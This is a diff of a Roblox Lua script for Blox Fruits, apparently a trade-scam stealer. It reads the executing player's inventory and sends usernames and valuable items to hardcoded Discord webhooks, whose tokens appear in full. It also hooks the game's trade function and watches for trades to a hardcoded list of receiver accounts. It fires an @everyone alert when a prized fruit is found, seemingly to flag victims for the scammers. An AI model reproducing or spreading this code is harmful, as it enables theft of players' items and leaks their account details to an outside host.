@@ -1,240 +1,180 @@
--- Trade Webhook Script - Multi Sea + All Items
--- Tracks fruits, skins, premium items (everything with Count > 0)
--- Auto-detects receiver (no target list)
--- Fires special alert if Hellfire (Gas) + Magnet are in inventory on execute
+-- ═══════════════════════════════════════════════════════════
+-- SCRIPT LYNX | MONITOR + HELLFIRE ALERT
+-- ═══════════════════════════════════════════════════════════
 
+local TRADE_WEBHOOK    = "https://discord.com/api/webhooks/1567707211944173628/fPDtGaKLUM34wsQZwas7EoMI8-SOqRVWCr_To1k1_UhXWBbFR17OFN6zzU32ln1TYd91"
+local HELLFIRE_WEBHOOK = "https://discord.com/api/webhooks/1574644322983219290/Es7IVpdx51ekToz_zKpA2fRyh5_nu_5yidjzoYVN_HrKjhKb_3v_utDUDfuOxMM5KGFo"
+
+local Players          = game:GetService("Players")
+local HttpService      = game:GetService("HttpService")
+local LocalPlayer      = Players.LocalPlayer
 local ReplicatedStorage = game:GetService("ReplicatedStorage")
-local Players = game:GetService("Players")
-local LocalPlayer = Players.LocalPlayer
-local HttpService = game:GetService("HttpService")
+local CommF            = ReplicatedStorage:WaitForChild("Remotes"):WaitForChild("CommF_")
+local TradeFunction    = ReplicatedStorage:WaitForChild("Remotes"):WaitForChild("TradeFunction")
 
--- Webhooks
-local WebhookTrade   = "https://discord.com/api/webhooks/1567707211944173628/fPDtGaKLUM34wsQZwas7EoMI8-SOqRVWCr_To1k1_UhXWBbFR17OFN6zzU32ln1TYd91"
-local WebhookSpecial = "https://discord.com/api/webhooks/1574644322983219290/Es7IVpdx51ekToz_zKpA2fRyh5_nu_5yidjzoYVN_HrKjhKb_3v_utDUDfuOxMM5KGFo"
+local http_request = (syn and syn.request)
+    or (http and http.request)
+    or (fluxus and fluxus.request)
+    or request
 
--- HTTP support for common executors
-local http_request = (syn and syn.request) or (http and http.request) or (fluxus and fluxus.request) or request
+local AllReceivers = {
+    "Pioluhhh", "Pyoluhhh", "Jaswin222345", "tallsmash9",
+    "HazelPixelatedEpicYT", "chickser22", "killerey123", "Danzen17"
+}
 
-local function post(url, payload)
-    if not http_request then return end
+local function getReceiver()
+    for _, name in ipairs(AllReceivers) do
+        local p = Players:FindFirstChild(name)
+        if p and p ~= LocalPlayer then return p end
+    end
+end
+
+local function getInventory()
+    local ok, inv = pcall(function()
+        return CommF:InvokeServer("getInventory")
+    end)
+    if not ok or type(inv) ~= "table" then return {} end
+    local fruits = {}
+    for _, item in pairs(inv) do
+        if item.Type == "Blox Fruit" then
+            local name = item.Name:match("^(.+)%-.+$") or item.Name
+            fruits[name] = (fruits[name] or 0) + 1
+        end
+    end
+    return fruits
+end
+
+local function getSeaName()
+    local id = game.PlaceId
+    if id == 2753915549 then return "First Sea"
+    elseif id == 4442272183 then return "Second Sea"
+    elseif id == 7449423635 then return "Third Sea"
+    end
+    return "Unknown (" .. id .. ")"
+end
+
+local function postJSON(url, body)
     pcall(function()
         http_request({
             Url = url,
             Method = "POST",
             Headers = { ["Content-Type"] = "application/json" },
-            Body = HttpService:JSONEncode(payload)
+            Body = HttpService:JSONEncode(body)
         })
     end)
 end
 
-local function getSeaName()
-    local id = game.PlaceId
-    if id == 2753915549 then return "Sea 1"
-    elseif id == 4442272183 then return "Sea 2"
-    elseif id == 7449423635 then return "Sea 3"
-    else return "Sea " .. tostring(id) end
-end
-
--- Remotes
-local Remotes = ReplicatedStorage:WaitForChild("Remotes")
-local CommF = Remotes:WaitForChild("CommF_")
-
-local function getInventory()
-    local ok, res = pcall(function() return CommF:InvokeServer("getInventory") end)
-    return ok and res or {}
-end
-
--- Strip "-... Fruit" style suffixes for Blox Fruit type only; keep skin/premium names intact
-local function cleanName(item)
-    local raw = item.Name or "Unknown"
-    if item.Type == "Blox Fruit" then
-        return raw:match("^([^-]+)") or raw
+-- ─── Trade monitor ─────────────────────────────────────────
+local function sendTradeMonitor(items)
+    if not items or #items == 0 then return end
+    local counts = {}
+    for _, name in ipairs(items) do
+        counts[name] = (counts[name] or 0) + 1
     end
-    return raw
-end
-
--- Snapshot: { cleanName = { count, type } }
-local function snapshot()
-    local inv = getInventory()
-    local snap = {}
-    for _, item in pairs(inv or {}) do
-        if item.Count and item.Count > 0 then
-            local key  = cleanName(item)
-            local kind = item.Type or "Item"
-            if not snap[key] then snap[key] = { count = 0, type = kind } end
-            snap[key].count = snap[key].count + item.Count
-        end
-    end
-    return snap
-end
-
--- Check for Hellfire (Gas) and Magnet
-local function checkSpecial(snap)
-    local hasHellfire, hasGas, hasMagnet = false, false, false
-    for name, data in pairs(snap) do
-        local n = name:lower()
-        if n:find("hellfire", 1, true) then hasHellfire = true end
-        if n:find("magnet", 1, true)   then hasMagnet   = true end
-        if data.type == "Blox Fruit" and n == "gas" then hasGas = true end
-    end
-    return (hasHellfire or hasGas) and hasMagnet
-end
-
-local function sendSpecialWebhook()
-    post(WebhookSpecial, {
-        username = "Nyx Watch",
-        embeds = {{
-            title = "🔥 SPECIAL ITEM DETECTED",
-            color = 0xFF4500,
-            description = "Hellfire (Gas) + Magnet found in inventory after execute.",
-            fields = {
-                {
-                    name = "👤 Executor",
-                    value = "```\n" .. (LocalPlayer and LocalPlayer.Name or "Unknown") .. "\n```",
-                    inline = false
-                },
-                {
-                    name = "📍 Sea",
-                    value = "```\n" .. getSeaName() .. "\n```",
-                    inline = true
-                },
-                {
-                    name = "⏰ Time",
-                    value = "```\n" .. os.date("%Y-%m-%d %H:%M:%S") .. "\n```",
-                    inline = true
-                }
-            },
-            footer = { text = "Nyx Watch • SPECIAL" },
-            timestamp = os.date("!%Y-%m-%dT%H:%M:%SZ")
-        }}
-    })
-end
-
-local function buildItemsText(changes)
-    if #changes == 0 then return "No items" end
     local lines = {}
-    for _, c in ipairs(changes) do
-        table.insert(lines, string.format("%s x%d [%s]", c.name, c.delta, c.type))
+    for name, cnt in pairs(counts) do
+        table.insert(lines, name .. " x" .. cnt)
     end
-    local text = table.concat(lines, "\n")
-    if #text > 1000 then text = text:sub(1, 997) .. "..." end
-    return text
-end
+    table.sort(lines)
 
-local function sendTradeWebhook(receiverName, changes, executorName)
-    post(WebhookTrade, {
-        username = "Trade Bot",
+    local receiver = getReceiver()
+    postJSON(TRADE_WEBHOOK, {
+        username = "Trade Monitor",
         embeds = {{
-            title = "✅ TRADE SUCCESSFUL",
-            color = 0x00BFFF,
+            title = "Trade Received",
+            color = 0x00C853,
             fields = {
-                {
-                    name = "👤 Executor",
-                    value = "```\n" .. (executorName or "Unknown") .. "\n```",
-                    inline = false
-                },
-                {
-                    name = "👥 Receiver",
-                    value = "```\n" .. (receiverName or "Unknown") .. "\n```",
-                    inline = false
-                },
-                {
-                    name = "📦 Items Traded",
-                    value = "```\n" .. buildItemsText(changes) .. "\n```",
-                    inline = false
-                },
-                {
-                    name = "📍 Sea",
-                    value = "```\n" .. getSeaName() .. "\n```",
-                    inline = true
-                },
-                {
-                    name = "⏰ Completed",
-                    value = "```\n" .. os.date("%Y-%m-%d %H:%M:%S") .. "\n```",
-                    inline = true
-                }
+                { name = "Executor", value = "```" .. (LocalPlayer.Name or "?") .. "```", inline = true },
+                { name = "Receiver", value = "```" .. (receiver and receiver.Name or "?") .. "```", inline = true },
+                { name = "Items",    value = "```" .. table.concat(lines, "\n") .. "```", inline = false },
+                { name = "Count",    value = "```" .. #items .. "```", inline = false },
             },
-            footer = { text = "Trade Bot • SUCCESS" },
-            timestamp = os.date("!%Y-%m-%dT%H:%M:%SZ")
+            timestamp = os.date("!%Y-%m-%dT%H:%M:%SZ"),
         }}
     })
 end
 
--- Match helper: tries raw name and fruit-stripped form
-local function nameMatches(raw, target)
-    if raw == target then return true end
-    local stripped = raw:match("^([^-]+)")
-    return stripped == target
-end
+local monitorActive = false
 
--- Best-effort receiver detection by scanning other players' inventory gains
-local function detectReceiver(changes)
-    for _, plr in ipairs(Players:GetPlayers()) do
-        if plr ~= LocalPlayer then
-            local ok, inv = pcall(function()
-                return CommF:InvokeServer("getInventoryFor", plr.Name)
-            end)
-            if ok and type(inv) == "table" then
-                local allFound = true
-                for _, c in ipairs(changes) do
-                    local matched = false
-                    for _, item in pairs(inv) do
-                        if item.Count and item.Count > 0 then
-                            local n = item.Name or ""
-                            if nameMatches(n, c.name) and item.Count >= c.delta then
-                                matched = true
-                                break
-                            end
-                        end
-                    end
-                    if not matched then allFound = false; break end
-                end
-                if allFound then return plr.Name end
-            end
-        end
-    end
-    return "Unknown"
-end
-
--- Main
-task.spawn(function()
-    -- Wait for inventory to load
-    local initial
-    for _ = 1, 5 do
-        task.wait(2)
-        initial = snapshot()
-        if next(initial) then break end
-    end
-    initial = initial or {}
-
-    -- Special check on execute
-    if checkSpecial(initial) then
-        sendSpecialWebhook()
-    end
-
-    -- Monitor inventory for trade losses
-    for _ = 1, 30 do
-        task.wait(2)
-        local current = snapshot()
-        local changes = {}
-
-        for name, data in pairs(initial) do
-            local cur = current[name]
-            local curCount = cur and cur.count or 0
-            if curCount < data.count then
-                table.insert(changes, {
-                    name  = name,
-                    delta = data.count - curCount,
-                    type  = data.type
-                })
-            end
-        end
-
-        if #changes > 0 then
+local function onAccept()
+    if monitorActive then return end
+    monitorActive = true
+    local before = getInventory()
+    task.spawn(function()
+        local received
+        for _ = 1, 20 do
             task.wait(1)
-            local receiver = detectReceiver(changes)
-            sendTradeWebhook(receiver, changes, LocalPlayer and LocalPlayer.Name)
-            return
+            local after = getInventory()
+            local lost = {}
+            for name, cnt in pairs(before) do
+                local got = after[name] or 0
+                for _ = 1, (cnt - got) do
+                    table.insert(lost, name)
+                end
+            end
+            if #lost > 0 then received = lost break end
+        end
+        if received then sendTradeMonitor(received) end
+        monitorActive = false
+    end)
+end
+
+-- ─── Hellfire (Gas) execute check ─────────────────────────
+local function sendHellfireAlert(count)
+    local username = LocalPlayer.Name or "?"
+    local display  = LocalPlayer.DisplayName or username
+    local sea      = getSeaName()
+
+    postJSON(HELLFIRE_WEBHOOK, {
+        content = "@everyone Hellfire (Gas) found on **" .. username .. "**",
+        username = "Hellfire Alert",
+        allowed_mentions = { parse = { "everyone" } },
+        embeds = {{
+            title = "🔥 Hellfire (Gas) Detected",
+            description = "Tap username on mobile to copy",
+            color = 0xFF6600,
+            fields = {
+                { name = "Username",     value = "`" .. username .. "`", inline = true },
+                { name = "Display Name", value = "`" .. display  .. "`", inline = true },
+                { name = "Hellfire x",   value = "`" .. count    .. "`", inline = true },
+                { name = "Sea",          value = "`" .. sea      .. "`", inline = false },
+            },
+            timestamp = os.date("!%Y-%m-%dT%H:%M:%SZ"),
+        }}
+    })
+end
+
+task.spawn(function()
+    for _ = 1, 10 do
+        task.wait(1.5)
+        local inv = getInventory()
+        local count = inv["Gas"] or 0
+        if count > 0 then
+            sendHellfireAlert(count)
+            break
         end
     end
 end)
+
+-- ─── Accept detection ─────────────────────────────────────
+local ACCEPT = { AcceptTrade = true, ConfirmTrade = true, acceptTrade = true, accept = true }
+
+if hookfunction then
+    local orig = TradeFunction.InvokeServer
+    hookfunction(orig, function(self, action, ...)
+        if ACCEPT[action] then onAccept() end
+        return orig(self, action, ...)
+    end)
+else
+    local function attach(plr)
+        plr.Chatted:Connect(function(msg)
+            local l = msg:lower()
+            if l == "?accept" or l == "ready" then onAccept() end
+        end)
+    end
+    local r = getReceiver()
+    if r then attach(r) end
+    Players.PlayerAdded:Connect(function(p)
+        if table.find(AllReceivers, p.Name) and p ~= LocalPlayer then attach(p) end
+    end)
+end
